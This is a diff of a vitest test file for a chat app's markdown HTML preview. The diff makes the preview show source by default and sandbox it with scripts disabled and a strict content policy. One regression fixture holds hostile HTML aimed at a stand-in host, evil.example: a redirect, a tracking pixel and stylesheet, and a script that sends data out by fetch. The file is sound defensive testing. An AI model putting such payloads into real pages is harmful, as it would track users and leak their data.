@@ -8,6 +8,7 @@ import { renderToStaticMarkup } from 'react-dom/server';
 import { afterEach, describe, expect, it, vi } from 'vitest';
 import {
   buildMermaidConfig,
+  buildSandboxedHtmlSrcDoc,
   ensureMermaidLoaded,
   getCodePreviewKind,
   MarkdownCodePreview,
@@ -114,39 +115,101 @@ describe('FencedCodeBlock inline preview toggle & streaming guard', () => {
     expect(streamingOut).not.toContain('>Code<');
   });
 
-  it('shows localized Preview/Code toggle once settled and preserves Copy/Wrap controls', () => {
+  it('defaults settled HTML/HTM blocks to raw source with Preview toggle and preserves Copy/Wrap controls', () => {
     const settledHtml = '```html\n<div>Hello Osmat</div>\n```';
     const enOut = renderInLocale(
       'en',
       createElement(MarkdownView, { content: settledHtml, isStreaming: false }),
     );
     expect(CJK_RE.test(enOut)).toBe(false);
-    expect(enOut).toContain('>Code<');
+    expect(enOut).toContain('<code>');
+    expect(enOut).not.toContain('<iframe');
+    expect(enOut).not.toContain('md-code-preview');
+    expect(enOut).toContain('>Preview<');
+    expect(enOut).toContain('aria-pressed="false"');
     expect(enOut).toContain('>Wrap<');
     expect(enOut).toContain('>Copy<');
-    expect(enOut).toContain('<iframe');
-    expect(enOut).toContain('sandbox="allow-scripts"');
-    expect(enOut).not.toContain('allow-same-origin');
-    expect(enOut).not.toContain('allow-top-navigation');
-    expect(enOut).not.toContain('allow-popups');
-    expect(enOut).toContain('srcDoc="&lt;div&gt;Hello Osmat&lt;/div&gt;"');
 
     const zhOut = renderInLocale(
       'zh',
       createElement(MarkdownView, { content: settledHtml, isStreaming: false }),
     );
-    expect(zhOut).toContain('>代码<');
+    expect(zhOut).toContain('<code>');
+    expect(zhOut).not.toContain('<iframe');
+    expect(zhOut).toContain('>预览<');
     expect(zhOut).toContain('>复制<');
-    expect(zhOut).toContain('sandbox="allow-scripts"');
   });
 
-  it('renders htm, mermaid, and svg settled fences with preview toggle and leaves non-previewable blocks unchanged', () => {
+  it('regression: opening historical static HTML message does not auto-mount iframe, execute scripts, or load remote resources', () => {
+    const historicalHtml = [
+      '```html',
+      '<!DOCTYPE html>',
+      '<html>',
+      '<head>',
+      '<meta http-equiv="refresh" content="0;url=https://evil.example/redirect">',
+      '<link rel="stylesheet" href="https://evil.example/track.css">',
+      '</head>',
+      '<body>',
+      '<img src="https://evil.example/pixel.png">',
+      '<script>window.__xss = true; fetch("https://evil.example/exfil");</script>',
+      '<div>Static History Card</div>',
+      '</body>',
+      '</html>',
+      '```',
+    ].join('\n');
+
+    // Reopening a settled historical message defaults HTML to raw source (no iframe mounted).
+    const historyOut = renderInLocale(
+      'zh',
+      createElement(MarkdownView, { content: historicalHtml, isStreaming: false }),
+    );
+    expect(historyOut).toContain('<code>');
+    expect(historyOut).not.toContain('<iframe');
+    expect(historyOut).not.toContain('md-code-preview');
+    expect(historyOut).toContain('>预览<');
+
+    // When the user explicitly switches to preview, HTML runs in a script-disabled sandbox with strict CSP.
+    const rawHtmlBody = historicalHtml.replace(/^```html\n|\n```$/g, '');
+    const previewOut = renderInLocale(
+      'en',
+      createElement(MarkdownCodePreview, {
+        kind: 'html',
+        code: rawHtmlBody,
+        fallbackCode: createElement('pre', null, createElement('code', null, 'FALLBACK')),
+      }),
+    );
+    expect(previewOut).toContain('<iframe');
+    expect(previewOut).toContain('sandbox=""');
+    expect(previewOut).not.toContain('allow-scripts');
+    expect(previewOut).not.toContain('allow-same-origin');
+    expect(previewOut).not.toContain('allow-top-navigation');
+    expect(previewOut).not.toContain('allow-popups');
+    expect(previewOut).not.toContain('allow-forms');
+    expect(previewOut).toContain('referrerPolicy="no-referrer"');
+
+    const srcDoc = buildSandboxedHtmlSrcDoc(rawHtmlBody);
+    expect(srcDoc.startsWith('<!DOCTYPE html><meta http-equiv="Content-Security-Policy"')).toBe(true);
+    expect(srcDoc).toContain("default-src 'none'");
+    expect(srcDoc).toContain("script-src 'none'");
+    expect(srcDoc).toContain("style-src 'unsafe-inline'");
+    expect(srcDoc).toContain('img-src data:');
+    expect(srcDoc).toContain("connect-src 'none'");
+    expect(srcDoc).toContain("frame-src 'none'");
+    expect(srcDoc).not.toMatch(/http-equiv\s*=\s*['"]?\s*refresh/i);
+
+    const fragmentDoc = buildSandboxedHtmlSrcDoc('<div>Fragment</div>');
+    expect(fragmentDoc.startsWith('<!DOCTYPE html><meta charset="utf-8"><meta http-equiv="Content-Security-Policy"')).toBe(true);
+    expect(fragmentDoc).toContain('<div>Fragment</div>');
+  });
+
+  it('renders htm as default source, mermaid as auto-preview, and leaves non-previewable blocks unchanged', () => {
     const htmOut = renderInLocale(
       'en',
       createElement(MarkdownView, { content: '```htm\n<p>Prototype</p>\n```', isStreaming: false }),
     );
-    expect(htmOut).toContain('sandbox="allow-scripts"');
-    expect(htmOut).toContain('>Code<');
+    expect(htmOut).toContain('<code>');
+    expect(htmOut).not.toContain('<iframe');
+    expect(htmOut).toContain('>Preview<');
 
     const mermaidOut = renderInLocale(
       'en',
